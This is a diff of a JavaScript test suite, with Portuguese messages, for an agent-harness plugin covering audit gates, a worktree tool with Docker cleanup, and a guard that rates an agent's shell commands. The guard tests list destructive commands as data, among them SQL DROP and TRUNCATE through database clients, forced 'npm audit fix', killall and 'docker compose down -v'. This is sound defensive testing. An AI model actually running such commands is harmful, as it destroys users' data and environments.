+  assert.equal(pmAudit().status, 1);
+  assert.equal(readFileSync(join(d, "args"), "utf8").trim(), "audit --audit-level=high --omit=dev");
+  cfg([ign("GHSA-35jh-r3h4-6jhm", "2999-12-31"), ign("GHSA-xvch-5gv4-984h", "2999-12-31")]);
+  const ok = pmAudit();
+  assert.equal(ok.status, 0, ok.stdout + ok.stderr);
+  assert.equal(readFileSync(join(d, "args"), "utf8").trim(), "audit --audit-level=high --omit=dev --json");
+  assert.match(ok.stdout, /ignorado até 2999-12-31/);
+  assert.equal(pmAudit("--all").status, 0);
+  assert.equal(readFileSync(join(d, "args"), "utf8").trim(), "audit --audit-level=high --json");
+  cfg([ign("GHSA-35jh-r3h4-6jhm", "2999-12-31")]);
+  assert.match(pmAudit().stdout, /✗ GHSA-xvch-5gv4-984h \(critical, minimist\)/);
+  cfg([ign("GHSA-35jh-r3h4-6jhm", "2000-01-01"), ign("GHSA-xvch-5gv4-984h", "2999-12-31")]);
+  const exp = pmAudit();
+  assert.equal(exp.status, 1);
+  assert.match(exp.stdout, /venceu em 2000-01-01/);
+  cfg([{ id: "GHSA-35jh-r3h4-6jhm", reason: "x", until: "2999-12-31" }]);
+  const inv = pmAudit();
+  assert.equal(inv.status, 1);
+  assert.match(inv.stderr, /falta issue/);
+});
+
+test("gates: com deps.auditIgnore e sem script, o gate security é o pm audit; script próprio ganha aviso", () => {
+  const d = dir({ "package.json": pkg({ scripts: { build: "tsc" } }) });
+  assert.equal(resolveGates(d, { name: "npm" }, {}).gates.some((g) => g.name === "security"), false, "sem exceções, nada muda");
+  assert.equal(resolveGates(d, { name: "npm" }, {}, null, { auditIgnore: [] }).gates.some((g) => g.name === "security"), false);
+  const g = resolveGates(d, { name: "npm" }, {}, null, { auditIgnore: [ign("GHSA-35jh-r3h4-6jhm", "2999-12-31")] }).gates.find((x) => x.name === "security");
+  assert.equal(g.display, "pm audit (deps.auditIgnore)");
+  assert.deepEqual(g.cmd.slice(0, 1), [process.execPath]);
+  assert.match(g.cmd[1], /pm\.mjs$/);
+  assert.deepEqual(g.cmd.slice(2), ["audit"]);
+  const s = dir({ "package.json": pkg({ scripts: { "security:check": "npm audit --audit-level=high" } }) });
+  const r = resolveGates(s, { name: "npm" }, {}, null, { auditIgnore: [ign("GHSA-35jh-r3h4-6jhm", "2999-12-31")] });
+  assert.equal(r.gates.find((x) => x.name === "security").source, "script security:check");
+  assert.match(r.warnings.join("\n"), /não lê deps\.auditIgnore/);
+});
+
+test("pm: auditCmd com json para o filtro das exceções", () => {
+  assert.deepEqual(auditCmd({ name: "npm" }, { json: true }), ["npm", "audit", "--audit-level=high", "--omit=dev", "--json"]);
+  assert.deepEqual(auditCmd({ name: "pnpm" }, { json: true }), ["pnpm", "audit", "--audit-level", "high", "--prod", "--json"]);
+  assert.deepEqual(auditCmd({ name: "yarn", version: "1.22.22" }, { json: true }), ["yarn", "audit", "--groups", "dependencies", "--json"]);
+  assert.deepEqual(auditCmd({ name: "yarn", version: "1.22.22" }, { json: true, prod: false }), ["yarn", "audit", "--json"]);
+  assert.deepEqual(auditCmd({ name: "yarn", version: "4.1.0" }, { json: true }), ["yarn", "npm", "audit", "--all", "--recursive", "--severity", "high", "--environment", "production", "--json"]);
+  assert.deepEqual(auditCmd({ name: "bun" }, { json: true }), ["bun", "audit", "--audit-level=high", "--json"]);
 });
 
 test("pm: --filter traduz para o workspace de cada gerenciador", () => {
@@ -514,10 +1389,30 @@ test("guard: rm e segredos", () => {
   assert.equal(evaluate("Edit", { file_path: "/repo/.env" }, G).decision, "ask");
 });
 
+test("guard: correção automática do audit fora dos ranges é bloqueada", () => {
+  for (const c of ["npm audit fix --force", "npm audit fix -f", "npx -y npm@11.6.0 audit fix --force", "cd app && npm audit fix --force 2>&1 | tail", "bun audit fix --latest", "sudo npm audit fix --force=true"]) {
+    const v = bash(c);
+    assert.equal(v?.decision, "deny", c);
+    assert.match(v.reason, /ordem de correção/, c);
+  }
+  for (const c of ["npm audit fix", "npm audit fix --force --dry-run", "npm audit", "bun audit fix", "pnpm audit --fix", "pnpm audit --fix=update", "yarn npm audit --all", "echo npm audit fix --force", 'git commit -m "npm audit fix --force"']) {
+    assert.notEqual(bash(c)?.decision, "deny", c);
+  }
+  // O modo sandbox mantém o deny.
+  assert.equal(evaluate("Bash", { command: "npm audit fix --force" }, { ...G, mode: "sandbox" }).decision, "deny");
+});
+
 test("guard: banco, docker e flags perigosas", () => {
   assert.equal(bash("npx prisma migrate reset").decision, "ask");
   assert.equal(bash("psql -c 'DROP DATABASE x'").decision, "ask");
   assert.equal(bash("docker compose down -v").decision, "ask");
+  assert.equal(bash("wt clean --yes --volumes").decision, "ask");
+  assert.equal(bash("wt clean --volumes --yes 2>&1 | tail -3").decision, "ask");
+  for (const c of ["wt clean --yes=true --volumes=true", "node /x/plugins/flow/scripts/wt.mjs clean --yes --volumes", "/x/scripts/wt.mjs clean --yes --volumes", "pm exec wt clean --yes --volumes", "npx wt clean --volumes --yes"]) {
+    assert.equal(bash(c).decision, "ask", c);
+  }
+  assert.equal(bash("wt clean --yes"), null);
+  assert.equal(bash("wt clean --volumes"), null);
   assert.equal(bash("pkill -f 'turbo run dev'").decision, "ask");
   assert.equal(bash("killall node").decision, "ask");
   assert.equal(bash("kill 4242"), null);
@@ -559,9 +1454,15 @@ test("gates: lint:check com biome lint avisa que a CI (biome ci) confere mais", 
   const lintOnly = dir({ "package.json": pkg({ scripts: { "format:check": "biome format .", "lint:check": "biome lint ." } }) });
   const r = resolveGates(lintOnly, { name: "npm" }, {});
   assert.deepEqual(r.gates.map((g) => g.name), ["format", "lint"]);
-  assert.match(r.warnings.join(), /biome lint.*biome check \./);
-  const check = dir({ "package.json": pkg({ scripts: { "lint:check": "biome check ." } }) });
+  assert.match(r.warnings.join(), /biome lint.*biome check --error-on-warnings \./);
+  const check = dir({ "package.json": pkg({ scripts: { "lint:check": "biome check --error-on-warnings ." } }) });
   assert.deepEqual(resolveGates(check, { name: "npm" }, {}).warnings, []);
+});
+
+test("gates: lint:check com Biome sem --error-on-warnings avisa que aviso não reprova (#141)", () => {
+  const warns = (script) => resolveGates(dir({ "package.json": pkg({ scripts: { "lint:check": script } }) }), { name: "npm" }, {}).warnings;
+  for (const s of ["biome check .", "biome ci .", "pnpm exec biome check apps/web"]) assert.match(warns(s).join(), /sem --error-on-warnings: aviso de lint não reprova/, s);
+  for (const s of ["biome check --error-on-warnings .", "biome ci --error-on-warnings apps/api", "eslint .", "turbo run lint:check"]) assert.deepEqual(warns(s), [], s);
 });
 
 test("wt: nomes, portas e env", () => {
@@ -578,6 +1479,43 @@ test("wt: nomes, portas e env", () => {
 });
 
 import { closingRefs } from "../plugins/flow/scripts/lib/forge.mjs";
+test("gates: falha com saída longa mostra as linhas de falha do meio e grava o log completo (#234)", () => {
+  const noise = ["Pulling postgres", "Tests: 12 passed, 0 failed", "console.error: esperado no teste", ...Array.from({ length: 40 }, (_, i) => `pull ${i}`)];
+  const out = [...noise, " FAIL  src/a.e2e.test.ts > cria pedido", "AssertionError: expected 201 to be 200", ...Array.from({ length: 80 }, (_, i) => `turbo ${i}`), "ERROR  run failed: command  exited (1)"].join("\n");
+  const ex = failureExcerpt(out);
+  assert.equal(ex.omitted, noise.length + 2 + 80 + 1 - 60);
+  assert.deepEqual(ex.failures, ["44:  FAIL  src/a.e2e.test.ts > cria pedido", "45: AssertionError: expected 201 to be 200"], "sem falso positivo do ruído");
+  assert.match(ex.text, /\[linhas de falha no trecho omitido\]\n {2}44: {2}FAIL/);
+  assert.equal(ex.text.split("\n").at(-1), "ERROR  run failed: command  exited (1)");
+  // Muitas falhas: ficam as últimas, mais perto do resumo.
+  const many = failureExcerpt([...Array.from({ length: 30 }, (_, i) => `not ok ${i}`), ...Array.from({ length: 60 }, () => "x")].join("\n"));
+  assert.equal(many.failures.length, 20);
+  assert.match(many.failures.at(-1), /not ok 29$/);
+  assert.match(many.text, /mais 10 antes, no log/);
+  assert.deepEqual(failureExcerpt("a\nb"), { text: "a\nb", omitted: 0, failures: [] });
+  assert.match(failureExcerpt(Array.from({ length: 70 }, (_, i) => `l${i}`).join("\n")).text, /^\[… 10 linha\(s\) omitida\(s\); últimas 60\]/);
+
+  const d = dir({ "package.json": pkg({ scripts: { test: `node -e "for(let i=0;i<100;i++)console.log('linha '+i);console.error('FAIL x.test');for(let i=0;i<100;i++)console.log('fim '+i);process.exit(1)"` } }) });
+  execFileSync("git", ["init", "-q"], { cwd: d });
+  const r = spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/gates.mjs"), "--json"], { cwd: d, encoding: "utf8" });
+  assert.equal(r.status, 1, r.stderr);
+  const t = JSON.parse(r.stdout).results.find((x) => x.name === "test");
+  assert.match(t.tail, /FAIL x\.test/);
+  assert.equal(t.log, join(realpathSync(d), ".git/agent-harness/gates/test.log"));
+  assert.ok(readFileSync(t.log, "utf8").includes("linha 0"), "log completo com o começo da saída");
+  assert.equal(statSync(t.log).mode & 0o777, 0o600);
+  assert.equal(execFileSync("git", ["status", "--porcelain"], { cwd: d, encoding: "utf8" }).includes("agent-harness"), false);
+});
+
+test("guard: SQL destrutivo só pede confirmação com cliente de banco na linha (#264)", () => {
+  const C = { root: "/repo", cwd: "/repo", branch: "feat/1", protectedBranches: ["main"] };
+  const sql = (command) => evaluate("Bash", { command }, C)?.reason === "comando SQL destrutivo";
+  for (const c of ['psql -c "drop table x"', "echo 'TRUNCATE TABLE pedidos' | psql app", 'docker exec db psql -U app -c "drop schema s cascade"', 'mysql -e "DROP DATABASE app"', "sqlite3 app.db 'drop table t'", 'npx prisma db execute --stdin <<< "drop table x"', 'docker compose exec db psql -c "drop table x"', 'kubectl exec pod -- psql -c "drop table x"', "cat x.sql | psql app && echo 'drop table x'", `sh -c "psql -c 'drop table x'"`, 'PGPASSWORD=x psql -c "drop table x"', `sh -c "echo 'drop table x'" | psql app`, "cp a b && echo 'truncate table t' | psql", `node -e "db.query('DROP TABLE x')"`, `python -c "c.execute('truncate table x')"`, 'pgcli -e "drop table x"']) assert.ok(sql(c), c);
+  for (const c of ["rg 'truncate table' docs", "grep -ri 'drop table' src", "git commit -m 'docs: explica drop table'", "forge pr create --title t --body 'evita drop table'", "gh pr comment 1 --body 'drop table'"]) assert.equal(sql(c), false, c);
+  // Deny de outro segmento vence o ask do SQL.
+  assert.equal(evaluate("Bash", { command: "psql -c 'drop table x'; git push --force origin main" }, C).decision, "deny");
+});
+
 test("forge: referências que o PR fecha", () => {
   const body = "Resumo\nIsso closes #9 no meio da frase\n\nCloses #12\n- Fixes #13.\n```\nCloses #99\n```\n";
   assert.deepEqual(closingRefs({ head: "fix/39", body }).map((r) => [r.number, r.source]), [[39, "branch"], [12, "body"], [13, "body"]]);
@@ -604,6 +1542,60 @@ test("wt: env só do wt × env com linha da pessoa", () => {
   assert.equal(isWtOnlyEnv(own, ["PORT"]), false);
 });
 
+test("typeFromTitle: tipo do Conventional Commit no título da issue", () => {
+  assert.equal(typeFromTitle("fix(flow): wt new sem --type"), "fix");
+  assert.equal(typeFromTitle("chore(agents): limpar"), "chore");
+  assert.equal(typeFromTitle("docs!: quebra"), "docs");
+  assert.equal(typeFromTitle("  feat: nova tela"), "feat");
+  assert.equal(typeFromTitle("harness: plugins somem"), null);
+  assert.equal(typeFromTitle("epic(flow): lote"), null);
+  assert.equal(typeFromTitle("Fix: maiúscula"), null);
+  assert.equal(typeFromTitle(undefined), null);
+});
+
+test("wt new: sem --type, usa o tipo do título da issue; --type e tipo/issue vencem; sem título, feat com aviso", () => {
+  const base = mkdtempSync(join(tmpdir(), "wt-type-"));
+  const origin = join(base, "origin.git");
+  const main = join(base, "app");
+  execFileSync("git", ["init", "-q", "--bare", "-b", "main", origin]);
+  execFileSync("git", ["clone", "-q", origin, main]);
+  const git = (...a) => execFileSync("git", ["-c", "user.email=t@t", "-c", "user.name=t", ...a], { cwd: main, encoding: "utf8" });
+  mkdirSync(join(main, ".harness"));
+  writeFileSync(join(main, ".harness/config.json"), JSON.stringify({ forge: "github", repo: "acme/app" }));
+  git("add", "."); git("commit", "-q", "-m", "init"); git("push", "-q", "origin", "main");
+  // gh falso: issue 471 é chore, 5 não tem tipo no título; outras rotas falham (como sem rede).
+  const bin = mkdtempSync(join(tmpdir(), "wt-type-bin-"));
+  const route = (r, data) => writeFileSync(join(bin, r.replace(/[/?&=]/g, "_") + ".json"), JSON.stringify(data));
+  writeFileSync(join(bin, "gh"), `#!/bin/sh\nf="${bin}/$(printf '%s' "$2" | tr '/?&=' '____').json"\n[ -f "$f" ] && exec cat "$f"\necho "rota inesperada: $*" >&2; exit 1\n`, { mode: 0o755 });
+  route("repos/acme/app/issues/471", { number: 471, title: "chore(agents): limpar AGENTS.md", state: "open", labels: [] });
+  route("repos/acme/app/issues/5", { number: 5, title: "harness: plugins somem", state: "open", labels: [] });
+  const wt = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/wt.mjs"), ...args], { cwd: main, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}` } });
+  const branchOf = (n) => execFileSync("git", ["branch", "--show-current"], { cwd: join(base, `app-${n}`), encoding: "utf8" }).trim();
+
+  let r = wt("new", "471", "--no-install");
+  assert.equal(r.status, 0, r.stderr);
+  assert.equal(branchOf(471), "chore/471");
+  assert.doesNotMatch(r.stderr, /aviso: .*tipo feat/);
+
+  r = wt("new", "5", "--no-install");
+  assert.equal(r.status, 0, r.stderr);
+  assert.equal(branchOf(5), "feat/5");
+  assert.match(r.stderr, /título sem tipo conhecido/);
+
+  r = wt("new", "6", "--no-install"); // rota sem resposta: forge falha, wt segue
+  assert.equal(r.status, 0, r.stderr);
+  assert.equal(branchOf(6), "feat/6");
+  assert.match(r.stderr, /não consegui ler o título/);
+
+  r = wt("new", "8", "--type", "docs", "--no-install");
+  assert.equal(r.status, 0, r.stderr);
+  assert.equal(branchOf(8), "docs/8");
+  r = wt("new", "fix/9", "--no-install");
+  assert.equal(r.status, 0, r.stderr);
+  assert.equal(branchOf(9), "fix/9");
+  assert.doesNotMatch(r.stderr, /aviso: .*tipo feat/);
+});
+
 test("wt new/rm: o .env criado pelo wt não bloqueia o rm; mudança de verdade bloqueia", () => {
   const base = mkdtempSync(join(tmpdir(), "wt-e2e-"));
   const origin = join(base, "origin.git");
@@ -621,6 +1613,11 @@ test("wt new/rm: o .env criado pelo wt não bloqueia o rm; mudança de verdade b
   const env = readFileSync(join(wtDir(7), ".env"), "utf8");
   assert.match(env, /^PORT=\d+$/m);
   assert.doesNotMatch(env, /COMPOSE_PROJECT_NAME/);
+  // O projeto não ignora o .env: o wt o põe no info/exclude comum, e ele não aparece no status nem entra no add -A (#216).
+  const exclude = join(main, ".git/info/exclude");
+  const envLines = () => readFileSync(exclude, "utf8").split("\n").filter((l) => l === "/.env").length;
+  assert.equal(envLines(), 1);
+  assert.equal(execFileSync("git", ["status", "--porcelain", "--untracked-files=all"], { cwd: wtDir(7), encoding: "utf8" }), "");
   const rm = wt("rm", "7");
   assert.equal(rm.status, 0, rm.stderr);
   assert.equal(existsSync(wtDir(7)), false);
@@ -648,6 +1645,7 @@ test("wt new/rm: o .env criado pelo wt não bloqueia o rm; mudança de verdade b
   delete st.envKeys;
   writeFileSync(state, JSON.stringify(st));
   assert.notEqual(wt("rm", "11").status, 0);
+  assert.equal(envLines(), 1, "vários wt new não repetem a linha");
 
   // 5) .env que veio pelo .worktreeinclude (ignorado no git): não é do wt, fica intacto no principal.
   writeFileSync(join(main, ".gitignore"), ".env\n");
@@ -665,7 +1663,304 @@ test("wt new/rm: o .env criado pelo wt não bloqueia o rm; mudança de verdade b
   git("add", "."); git("commit", "-q", "-m", "compose"); git("push", "-q", "origin", "main");
   assert.equal(wt("new", "10", "--no-install").status, 0);
   assert.match(readFileSync(join(wtDir(10), ".env"), "utf8"), /^COMPOSE_PROJECT_NAME=app_10$/m);
-  assert.equal(wt("rm", "10").status, 0);
+  // docker falso: o rm derruba o compose do worktree com os volumes; --keep-db preserva os volumes.
+  const bin = join(base, "bin");
+  mkdirSync(bin);
+  const calls = join(base, "docker.log");
+  writeFileSync(join(bin, "docker"), `#!/bin/sh\necho "$*" >> ${JSON.stringify(calls)}\n[ -n "$DOCKER_FAIL" ] && { echo "Cannot connect to the Docker daemon" >&2; exit 1; }\nexit 0\n`, { mode: 0o755 });
+  const fakeEnv = (extra = {}) => ({ ...process.env, PATH: `${bin}:${process.env.PATH}`, ...extra });
+  const wtEnv = (env, ...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/wt.mjs"), ...args], { cwd: main, encoding: "utf8", env });
+  const rm10 = wtEnv(fakeEnv(), "rm", "10");
+  assert.equal(rm10.status, 0, rm10.stderr);
+  // Além do projeto do estado, o rm lista os contêineres que subiram de dentro da pasta (#345); aqui, nenhum.
+  assert.deepEqual(readFileSync(calls, "utf8").split("\n").filter((l) => l.startsWith("compose")), ["compose -p app_10 down --remove-orphans --volumes"]);
+  assert.equal(wt("new", "13", "--no-install").status, 0);
+  assert.equal(wtEnv(fakeEnv(), "rm", "13", "--keep-db").status, 0);
+  assert.match(readFileSync(calls, "utf8"), /^compose -p app_13 down --remove-orphans$/m);
+  // Docker fora do ar: avisa e remove o worktree mesmo assim.
+  assert.equal(wt("new", "14", "--no-install").status, 0);
+  const rm14 = wtEnv(fakeEnv({ DOCKER_FAIL: "1" }), "rm", "14");
+  assert.equal(rm14.status, 0, rm14.stderr);
+  assert.match(rm14.stderr, /aviso: não derrubei o compose app_14 nem os volumes dele: Cannot connect to the Docker daemon/);
+  assert.equal(existsSync(wtDir(14)), false);
+  // O aviso vai também na última linha, para quem roda `wt rm … | tail -1` (#231).
+  assert.match(rm14.stdout.trim().split("\n").pop(), /^removido .*app-14; branch feat\/14 apagada; AVISO: compose app_14 não derrubado \(os volumes ficaram: veja wt clean\)$/);
+  assert.doesNotMatch(rm10.stdout, /AVISO/);
+});
+
+test("orphanVolumes: só volume de projeto <repo>_<nº> sem worktree (#231)", () => {
+  const ls = ["app_10_pg\tapp_10", "app_11_pg\tapp_11", "app_pg\tapp", "app_api_pg\tapp_api", "app_12x_pg\tapp_12x", "solto\t", "outro_10_pg\toutro_10", "fixo\tapp_13", ""].join("\n");
+  assert.deepEqual(orphanVolumes(ls, "app", ["app_11"]), [{ name: "app_10_pg", project: "app_10" }, { name: "fixo", project: "app_13" }]);
+  assert.deepEqual(orphanVolumes("", "app", []), []);
+});
+
+test("wt clean: lista os volumes órfãos e só apaga com --yes --volumes (#231)", () => {
+  const base = mkdtempSync(join(tmpdir(), "wt-vol-"));
+  const origin = join(base, "origin.git");
+  const main = join(base, "app");
+  execFileSync("git", ["init", "-q", "--bare", "-b", "main", origin]);
+  execFileSync("git", ["clone", "-q", origin, main]);
+  const git = (...a) => execFileSync("git", ["-c", "user.email=t@t", "-c", "user.name=t", ...a], { cwd: main });
+  writeFileSync(join(main, "compose.yaml"), "services: {}\n");
+  git("add", "."); git("commit", "-q", "-m", "init"); git("push", "-q", "origin", "main");
+  // docker falso: `volume ls` devolve a lista do arquivo; `volume rm` registra e falha para o volume "preso".
+  const bin = join(base, "bin");
+  mkdirSync(bin);
+  const calls = join(base, "docker.log");
+  const list = join(base, "volumes.tsv");
+  writeFileSync(list, ["app_20_pg\tapp_20", "app_21_pg\tapp_21", "app_22_preso\tapp_22", "app_pg\tapp", "app_api_pg\tapp_api", "app_2024_pg\tapp_2024", "app_23_pg\tapp_23"].join("\n") + "\n");
+  // Pasta irmã cujo nome dá o mesmo projeto (outro repositório `app_2024`): o volume não é órfão deste repo.
+  mkdirSync(join(base, "app_2024"));
+  writeFileSync(join(bin, "docker"), `#!/bin/sh
+echo "$*" >> ${JSON.stringify(calls)}
+[ -n "$DOCKER_FAIL" ] && { echo "Cannot connect to the Docker daemon" >&2; exit 1; }
+case "$1 $2" in
+  "volume ls") cat ${JSON.stringify(list)} ;;
+  "volume rm") case "$3" in *preso) echo "Error response from daemon: volume is in use" >&2; exit 1 ;; esac ;;
+esac
+exit 0
+`, { mode: 0o755 });
+  const wt = (env, ...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/wt.mjs"), ...args], { cwd: main, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}`, ...env } });
+  const rmCalls = () => (existsSync(calls) ? readFileSync(calls, "utf8") : "").split("\n").filter((l) => l.startsWith("volume rm"));
+  // O worktree 21 existe: o volume dele não é órfão. O do principal (app) e o de outro repo (app_api) também não.
+  assert.equal(wt({}, "new", "21", "--no-install").status, 0);
+  // O 23 está prunable (pasta sumiu, como um disco desmontado): o volume dele também fica fora.
+  assert.equal(wt({}, "new", "23", "--no-install").status, 0);
+  renameSync(join(base, "app-23"), join(base, "fora-23"));
+
+  const dry = wt({}, "clean");
+  assert.equal(dry.status, 0, dry.stderr);
+  const plan = JSON.parse(dry.stdout);
+  assert.deepEqual(plan.volumes, ["app_20_pg", "app_22_preso"]);
+  assert.match(plan.hint, /wt clean --yes --volumes/);
+  assert.match(readFileSync(calls, "utf8"), /^volume ls --filter dangling=true --format /m);
+
+  // --yes sem --volumes e --volumes sem --yes não apagam volume.
+  const yes = JSON.parse(wt({}, "clean", "--yes").stdout);
+  assert.deepEqual(yes.volumes, []);
+  assert.deepEqual(yes.volumesKept, ["app_20_pg", "app_22_preso"]);
+  assert.equal(JSON.parse(wt({}, "clean", "--volumes").stdout).dryRun, true);
+  // --volumes=false não apaga: a flag não recebe valor.
+  const withValue = wt({}, "clean", "--yes", "--volumes=false");
+  assert.equal(withValue.status, 2);
+  assert.match(withValue.stderr, /--volumes não recebe valor/);
+  assert.deepEqual(rmCalls(), []);
+
+  // --yes --volumes: apaga um por vez; o que o Docker recusa aparece em volumesFailed e o exit é 1.
+  const applied = wt({}, "clean", "--yes", "--volumes");
+  assert.equal(applied.status, 1);
+  const out = JSON.parse(applied.stdout);
+  // O `wt clean --yes` acima fez o prune do 23: sem worktree registrado, o volume dele agora é órfão.
+  assert.deepEqual(out.volumes, ["app_20_pg", "app_23_pg"]);
+  assert.deepEqual(out.volumesFailed, [{ name: "app_22_preso", error: "Error response from daemon: volume is in use" }]);
+  assert.deepEqual(rmCalls(), ["volume rm app_20_pg", "volume rm app_22_preso", "volume rm app_23_pg"]);
+
+  // Docker fora do ar: o dry-run segue sem volumes; com --volumes, avisa.
+  const off = wt({ DOCKER_FAIL: "1" }, "clean");
+  assert.equal(off.status, 0);
+  assert.deepEqual(JSON.parse(off.stdout).volumes, []);
+  assert.equal(off.stderr, "");
+  const offYes = wt({ DOCKER_FAIL: "1" }, "clean", "--yes", "--volumes");
+  assert.equal(offYes.status, 0);
+  assert.match(offYes.stderr, /aviso: não listei os volumes do Docker: Cannot connect to the Docker daemon/);
+});
+
+test("compose por pasta: projetos de dentro do worktree e de pastas irmãs apagadas (#345)", () => {
+  const ps = ["app-17\t/w/app-17", "app-17\t/w/app-17", "app_18\t/w/app-18/apps/api", "app\t/w/app", "app-1\t/w/app-10", "outro-17\t/w/outro-17", "app-gateway\t/w/app-gateway", "app\t/w/app-19", "sem-pasta\t", "\t/w/x", ""].join("\n");
+  const projects = parseComposePs(ps);
+  assert.deepEqual(projects.map((p) => p.project), ["app-17", "app_18", "app", "app-1", "outro-17", "app-gateway"]);
+  assert.deepEqual(projects.find((p) => p.project === "app").dirs, ["/w/app", "/w/app-19"]);
+  assert.deepEqual(composeProjectsIn(projects, "/w/app-17"), ["app-17"]);
+  assert.deepEqual(composeProjectsIn(projects, "/w/app-18"), ["app_18"]);
+  assert.deepEqual(composeProjectsIn(projects, "/w/app-1"), [], "app-10 não está dentro de app-1");
+  // O projeto `app` subiu também do checkout principal (env copiado): o rm do 19 não o derruba.
+  assert.deepEqual(composeProjectsIn(projects, "/w/app-19"), []);
+  // Órfão: pasta irmã <repo>-<nº> apagada e fora dos worktrees registrados. O checkout principal, outro repo e uma
+  // irmã sem número (app-gateway, que pode ser outro repositório) não.
+  const gone = new Set(["/w/app-17", "/w/app-18", "/w/app-10", "/w/app-gateway", "/w/app-19"]);
+  const orphans = orphanComposeProjects(projects, "/w/app", ["/w/app", "/w/app-10"], (d) => !gone.has(d));
+  assert.deepEqual(orphans.map((p) => p.project), ["app-17", "app_18"]);
+  // Volume do projeto com o nome da pasta (<pasta>-<nº>) também é órfão; <pasta>-api não.
+  const ls = ["app-17_pg\tapp-17", "app-api_pg\tapp-api", "app_19_pg\tapp_19", ""].join("\n");
+  assert.deepEqual(orphanVolumes(ls, "app", [], "app").map((v) => v.name), ["app-17_pg", "app_19_pg"]);
+  assert.deepEqual(orphanVolumes(ls, "app", []).map((v) => v.name), ["app_19_pg"]);
+});
+
+test("wt sync, rm e clean: worktree criado com git worktree add não deixa compose no ar (#345)", () => {
+  const base = mkdtempSync(join(tmpdir(), "wt-orphan-"));
+  const origin = join(base, "origin.git");
+  const main = join(base, "app");
+  execFileSync("git", ["init", "-q", "--bare", "-b", "main", origin]);
+  execFileSync("git", ["clone", "-q", origin, main]);
+  const git = (...a) => execFileSync("git", ["-c", "user.email=t@t", "-c", "user.name=t", ...a], { cwd: main });
+  writeFileSync(join(main, "compose.yaml"), "services: {}\n");
+  writeFileSync(join(main, ".gitignore"), ".env\n");
+  git("add", "."); git("commit", "-q", "-m", "init"); git("push", "-q", "origin", "main");
+  // docker falso: `ps -a` devolve a lista do arquivo; o resto só registra.
+  const bin = join(base, "bin");
+  mkdirSync(bin);
+  const calls = join(base, "docker.log");
+  const list = join(base, "ps.tsv");
+  writeFileSync(join(bin, "docker"), `#!/bin/sh
+echo "$*" >> ${JSON.stringify(calls)}
+[ "$1 $2" = "ps -a" ] && cat ${JSON.stringify(list)}
+exit 0
+`, { mode: 0o755 });
+  const env = { ...process.env, PATH: `${bin}:${process.env.PATH}` };
+  const wt = (cwd, ...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/wt.mjs"), ...args], { cwd, encoding: "utf8", env });
+  const composeCalls = () => (existsSync(calls) ? readFileSync(calls, "utf8") : "").split("\n").filter((l) => l.startsWith("compose"));
+
+  // O fechamento do épico fez `git worktree add` + `wt sync`: o sync grava o COMPOSE_PROJECT_NAME do wt.
+  git("worktree", "add", "-q", "-b", "epic/16", join(base, "app-16"), "origin/main");
+  const w16 = join(base, "app-16");
+  // O env veio copiado do checkout principal, com o nome do compose dele: o sync não o adota (o rm derrubaria o
+  // stack do principal) e grava o do worktree.
+  writeFileSync(join(w16, ".env"), "COMPOSE_PROJECT_NAME=app\n");
+  const sync = wt(w16, "sync");
+  assert.equal(sync.status, 0, sync.stderr);
+  assert.match(sync.stderr, /troquei o COMPOSE_PROJECT_NAME do env \(app\) por app_16/);
+  assert.equal(JSON.parse(sync.stdout).composeProject, "app_16");
+  assert.equal(readEnv(join(w16, ".env")).COMPOSE_PROJECT_NAME, "app_16");
+  assert.deepEqual(JSON.parse(wt(w16, "sync").stdout).synced, [], "o segundo sync não muda nada");
+
+  // Mas o compose já tinha subido antes com o nome da pasta (app-16): o rm derruba os dois.
+  writeFileSync(list, [`app-16\t${w16}`, `app_16\t${w16}`, `app\t${main}`].join("\n") + "\n");
+  const rm = wt(main, "rm", "16");
+  assert.equal(rm.status, 0, rm.stderr);
+  assert.deepEqual(composeCalls(), ["compose -p app_16 down --remove-orphans --volumes", "compose -p app-16 down --remove-orphans --volumes"]);
+  assert.doesNotMatch(rm.stdout, /AVISO/);
+
+  // Worktree sem estado nenhum do wt (sem sync): o rm ainda acha o compose pela pasta; --keep-db mantém os volumes.
+  git("worktree", "add", "-q", "-b", "epic/17", join(base, "app-17"), "origin/main");
+  writeFileSync(list, `app-17\t${join(base, "app-17")}\n`);
+  rmSync(calls);
+  assert.equal(wt(main, "rm", "17", "--keep-db").status, 0);
+  assert.deepEqual(composeCalls(), ["compose -p app-17 down --remove-orphans"]);
+
+  // Pasta apagada por fora do wt: o clean lista o compose dela; o do principal, o de um worktree vivo e o de outro
+  // repo ficam fora. --yes derruba sem volumes; --yes --volumes, com.
+  assert.equal(wt(main, "new", "21", "--no-install").status, 0);
+  mkdirSync(join(base, "outro-5"));
+  writeFileSync(list, [`app-30\t${join(base, "app-30")}`, `app_31\t${join(base, "app-31", "apps/api")}`, `app_21\t${join(base, "app-21")}`, `app\t${main}`, `outro-5\t${join(base, "outro-5")}`].join("\n") + "\n");
+  rmSync(calls);
+  const dry = wt(main, "clean");
+  assert.equal(dry.status, 0, dry.stderr);
+  assert.deepEqual(JSON.parse(dry.stdout).compose, ["app-30", "app_31"]);
+  assert.deepEqual(composeCalls(), [], "dry-run não derruba nada");
+  const yes = JSON.parse(wt(main, "clean", "--yes").stdout);
+  assert.deepEqual(yes.compose, ["app-30", "app_31"]);
+  assert.match(yes.hint, /wt clean --yes --volumes/);
+  assert.deepEqual(composeCalls(), ["compose -p app-30 down --remove-orphans", "compose -p app_31 down --remove-orphans"]);
+  rmSync(calls);
+  assert.equal(wt(main, "clean", "--yes", "--volumes").status, 0);
+  assert.deepEqual(composeCalls(), ["compose -p app-30 down --remove-orphans --volumes", "compose -p app_31 down --remove-orphans --volumes"]);
+});
+
+test("wt new: leva a spec sem commit da feature ligada à issue e deixa o checkout principal intacto (#332)", () => {
+  const base = mkdtempSync(join(tmpdir(), "wt-spec-"));
+  const origin = join(base, "origin.git");
+  const main = join(base, "app");
+  execFileSync("git", ["init", "-q", "--bare", "-b", "main", origin]);
+  execFileSync("git", ["clone", "-q", origin, main]);
+  const git = (...a) => execFileSync("git", ["-c", "user.email=t@t", "-c", "user.name=t", ...a], { cwd: main, encoding: "utf8" });
